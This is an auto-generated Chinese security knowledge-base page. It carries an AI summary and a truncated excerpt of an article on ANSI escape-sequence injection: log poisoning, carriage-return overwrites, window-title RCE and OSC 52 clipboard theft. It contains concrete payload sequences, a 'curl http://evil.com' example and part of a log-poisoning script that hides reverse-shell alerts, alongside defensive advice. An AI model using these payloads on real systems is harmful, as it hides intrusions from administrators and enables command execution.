@@ -1,0 +1,322 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>「幻核-2」你的终端在“叛变”：ANSI 转义序列注入攻击 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>「幻核-2」你的终端在“叛变”：ANSI 转义序列注入攻击</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：「幻核-2」你的终端在&#34;叛变&#34; ANSI 转义序列注入攻击</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-05-18
+ · 作者：野指针 · <a href="https://xz.aliyun.com/news/92146" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">WEB安全</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：防御规避        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">- 攻击事件背景
+ANSI 转义序列源于 1978 年 DEC 发布的 VT100 终端，用于实现彩色文字、光标移动、清屏等控制功能。近半个世纪后，现代终端模拟器（xterm 等）依然忠实地解析这些以 ESC（0x1B）开头的字节序列。终端模拟器本质上是一个逐字节解析的状态机，它信任一切经过 PTY（伪终端）的数据，不区分“这是 ls 命令的输出”和“这是攻击者注入的控制序列”。这种数据平面与控制平面的混合，构成了终端侧的注入攻击根基。攻击者无需直接控制终端，只需在数据流的任意上游（HTTP 日志、SSH 用户名、文件名、Kubernetes 终止日志、curl/wget 输出等）注入字节即可。
+
+- 时间线
+1978 年：DEC 发布 VT100 终端，确立 ESC 开头的控制序列规范；
+2022 年：CVE-2022-45063 被披露，xterm 的 OSC 50（字体查询）响应中包含 BEL 字符（0x07），在 Zsh vi-mode 下 Ctrl+G 绑定到 list-expand 函数，可展开并执行 $(command) 命令替换，形成先例；
+2026-05-18：本文发布，系统性梳理 ANSI 转义序列注入的完整攻击面（日志投毒、回车覆写、窗口标题 RCE、DECRQSS 回显注入、OSC 52 剪贴板窃取）。
+
+- 攻击原理
+终端逐字节读取输入流，遇到 0x1B 即进入转义序列解析模式，按 CSI（ESC [）、OSC（ESC ]）、DCS（ESC P）、SGR（ESC [ n m）、单字符转义及控制字符分类执行。核心攻击原理包括：
+1) 视觉欺骗：\e[2J 清屏 + \e[H 光标归位可吞噬已渲染内容；\e[8m 开启隐藏文字属性使内容不可见；\r（0x0D）回车不换行，配合 \e[2K 擦除整行实现同行内容覆写；
+2) 输入注入实现 RCE：部分终端支持窗口标题查询（\e[21t），收到该序列时会把当前窗口标题作为键盘输入注入 stdin 缓冲区，Shell 随即执行——攻击者先用 OSC 2 将对齐后的命令写入标题，再触发查询即可完成从数据注入到代码执行的跃迁；
+3) DECRQSS 回显洞：部分终端构造 \eP$q 响应时将请求参数原样嵌入回显流；
+4) OSC 52 剪贴板读取：\e]52;c;?\a 请求终端返回剪贴板 base64 内容，配合 raw 模式捕获 TTY 响应即可窃取宿主机剪贴板。
+
+- 攻击详情
+1) 六大注入向量：HTTP 日志注入（GET /\x1b[2J 写入 access.log）、SSH 用户名注入（\x1b]2;evil\a 触发标题篡改）、恶意文件名（\e[31mVIRUS\e[0m）、Kubernetes 终止日志（kubectl describe pod 时劫持终端）、Python http.server 请求路径回显、curl/wget 响应体直送终端渲染；
+2) 日志投毒：在真实攻击痕迹（反弹 shell、/etc/shadow 外泄）后注入 \e[2J\e[H，再接伪造的“岁月静好”日志，管理员 cat 查看时真实告警被彻底吞噬；更隐蔽的变体是用 \e[8m 让关键告警“消失”，即使上下翻滚也看不到；
+3) 回车覆写：URL 伪装（恶意链接 evil.com/rootkit.sh 被覆写为 archive.ubuntu.com 合法地址）、校验和伪造（sha256 MISMATCH 瞬间刷新为 OK）、进程隐藏（ps 输出中 xmrig 挖矿进程被覆写伪装为内核线程 [kworker/0:1]）；因 \r 不是转义序列，可绕过 less -R 的过滤规则；
+4) 窗口标题 RCE 完整链：\e[8m 隐藏载荷 → \e]2;; id &gt; /tmp/title_rce_proof ; #\a 写入标题（前导分号吸收 ^[]l 杂质融合为无害别名 l，尾部 # 将终端追加杂质降级为注释）→ \e[21t 触发标题回灌 stdin → \e[0m 重置显示。在 allowWindowOps: true 的 xterm 中验证 RCE 成功；
+5) OSC 52 剪贴板窃取：Python PoC 切换 TTY raw 模式发送查询序列，异步捕获响应并 base64 解码，还原宿主机剪贴板内容。
+
+- 攻击特征
+1) 典型的防御规避属性：日志投毒直接污染应急响应第一步——日志审查，使取证起点即被污染；隐藏文字属性使告警对管理员肉眼不可见；回车覆写将挖矿进程伪装为系统内核线程、伪造哈希校验结果、伪装下载源，均属于主机层面的检测规避与痕迹隐藏技术；
+2) 纯逻辑滥用而非内存破坏：不利用任何内存漏洞，完全依赖终端合法特性的组合滥用，攻击载荷以字节序列形式静态潜伏于日志/文件名等介质中，cat 瞬间触发；
+3) 过滤盲区：\r 回车覆写不在任何“转义序列过滤器”的拦截名单上；
+4) 依赖终端配置：allowWindowOps、disallowedWindowOps、OSC 52 读取权限等配置直接决定攻击可行性，旧版或配置不当的终端（如 xterm）风险最高；
+5) 防御措施：禁止裸 cat 查看可疑文件，改用 cat -v、less 安全模式、hexdump -C、sed 过滤 ESC 字节、less -U；加固层面在 ~/.Xresources 设置 XTerm*allowWindowOps: false、~/.tmux.conf 关闭 allow-passthrough，并通过正则清洗管道数据剥离全部 ANSI/VT 序列与危险控制字符。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T21:47:48</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>「幻核-2」你的终端在&#34;叛变&#34; ANSI 转义序列注入攻击</p>
+    <div class="analysis" style="white-space:pre-wrap;">引子：一条看不见的绳索
+1978 年，DEC 发布了 VT100 终端。为了让这台&#34;哑终端&#34;能显示彩色文字、移动光标、清屏，他们设计了一套控制序列——以
+ESC
+（0x1B）开头的字节序列。这就是 ANSI 转义序列的源头。近半个世纪后，现代终端模拟器依然忠实地解析这些序列。
+ANSI 转义序列：终端的&#34;神经系统&#34;
+在攻击之前，先搞清楚弹药长什么样。
+终端模拟器是一个
+状态机
+。它逐字节读取输入流，遇到普通字符就渲染，遇到
+0x1B
+（ESC）就进入转义序列解析模式。根据 ESC 后面跟的字符不同，序列被分为几大类：
+类型
+格式
+功能示例
+HEX 字节
+CSI
+ESC [ &lt;params&gt; &lt;letter&gt;
+\e[2J
+清屏 /
+\e[6n
+查询光标位置
+1b 5b 32 4a
+/
+1b 5b 36 6e
+OSC
+ESC ] &lt;n&gt; ; &lt;data&gt; BEL
+\e]2;title\a
+设置窗口标题
+1b 5d 32 3b 74 69 74 6c 65 07
+DCS
+ESC P &lt;data&gt; ST
+\eP$qm\e\\
+查询图形渲染状态
+1b 50 24 71 6d 1b 5c
+SGR
+ESC [ &lt;n&gt; m
+\e[31m
+红色 /
+\e[8m
+隐藏文字
+1b 5b 33 31 6d
+/
+1b 5b 38 6d
+单字符
+ESC &lt;char&gt;
+\ec
+完全重置终端
+1b 63
+控制字符
+单字节
+0x00-0x1F
+\r
+回车（光标移到行首）
+0d
+终端模拟器信任一切经过 PTY（伪终端）的数据。它不区分&#34;这是 ls 命令的输出&#34;和&#34;这是攻击者注入的控制序列&#34;。这种数据/控制平面的混合，正是 Web 安全中&#34;混合信道&#34;问题的终端版本。
+谁在喂你的终端吃&#34;毒药&#34;？
+攻击者不需要直接控制你的终端，只需要在数据流的任意上游注入字节。
+01 / HTTP 日志注入
+攻击者发送
+GET /\x1b[2J HTTP/1.1
+，Apache/Nginx 将原始字节写入 access.log。管理员
+cat
+日志时，终端执行清屏。
+02 / SSH 用户名注入
+以
+\x1b]2;evil\a
+作为用户名尝试 SSH 登录。syslog 记录该用户名，管理员查看 auth.log 时触发标题篡改。
+03 / 恶意文件名
+创建名为
+$&#39;\e[31mVIRUS\e[0m&#39;
+的文件。任何
+ls
+该目录的用户都会看到红色的 VIRUS 文字——或更糟的效果。
+04 / Kubernetes 终止日志
+Pod 向
+/dev/termination-log
+写入转义序列。运维执行
+kubectl describe pod
+时，终端被劫持。
+05 / Python HTTP Server
+python3 -m http.server
+会将请求路径原样打印到终端。访问
+/?%1b[2J
+即可注入。
+06 / curl / wget 输出
+恶意服务器在 HTTP 响应体中嵌入转义序列。
+curl http://evil.com
+的输出直接送入终端渲染。
+实验环境
+安装 xterm（经典 X11 终端，漏洞最多的老前辈）
+sudo apt update &amp;&amp; sudo apt install -y xterm
+创建实验工作目录
+mkdir -p ~/ansi-lab &amp;&amp; cd ~/ansi-lab
+验证终端对转义序列的基本解析能力
+printf &#39;\e[31mRED\e[0m \e[32mGREEN\e[0m \e[34mBLUE\e[0m\n&#39;
+日志投毒：让管理员看到&#34;一切正常&#34;
+攻击者在日志中注入清屏序列，管理员看到的输出完全被伪造。
+原理
+当终端遇到
+\e[2J
+（清屏）和
+\e[H
+（光标归位）时，之前所有显示内容都会消失。攻击者只需要在日志文件的关键位置注入这两个序列，然后在后面接上伪造的&#34;正常&#34;内容。管理员执行
+cat
+查看日志时，终端先渲染真实日志，然后执行清屏，最后显示伪造内容——真实的告警信息被彻底吞噬。
+log_poison.sh
+#!/bin/bash
+  
+  LOG_FILE=&#34;/tmp/demo_app.log&#34;
+  
+  # ------------------------------------------------------------------------------
+  # 阶段一：写入真实日志（包含敏感的攻击痕迹）
+  # ------------------------------------------------------------------------------
+  echo &#34;[2026-05-17 10:03:01] INFO: Application started on port 8080&#34; &gt; &#34;$LOG_FILE&#34;
+  echo &#34;[2026-05-17 10:03:02] INFO: Database connection established&#34; &gt;&gt; &#34;$LOG_FILE&#34;
+  echo &#34;[2026-05-17 10:15:33] WARN: Failed login attempt from 10.0.0.99&#34; &gt;&gt; &#34;$LOG_FILE&#34;
+  echo &#34;[2026-05-17 10:15:34] CRITICAL: Reverse shell established to 10.0.0.99:4444&#34; &gt;&gt; &#34;$LOG_FILE&#34;
+  echo &#34;[2026-05-17 10:15:35] CRITICAL: /etc/shadow exfiltrated&#34; &gt;&gt; &#34;$LOG_FILE&#34;
+  
+  # ------------------------------------------------------------------------------
+  # 阶段二：注入 ANSI 控制序列（劫持终端 TTY 渲染）
+  # ------------------------------------------------------------------------------
+  # \e[2J -&gt; 强制清除当前终端屏幕上的所有内容
+  # \e[H  -&gt; 将终端光标强制移回左上角 (0,0) 位置
+  printf &#39;\e[2J\e[H&#39; &gt;&gt; &#34;$LOG_FILE&#34;
+  
+  # ------------------------------------------------------------------------------
+  # 阶段三：写入伪造日志（视觉欺骗，制造“岁月静好”的假象）
+  # ------------------------------------------------------------------------------
+  echo &#34;[2026-05-17 10:03:01] INFO: Application started on port 8080&#34; &gt;&gt; &#34;$LOG_FILE&#34;
+  echo &#34;[2026-05-17 10:03:02] INFO: Database c
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
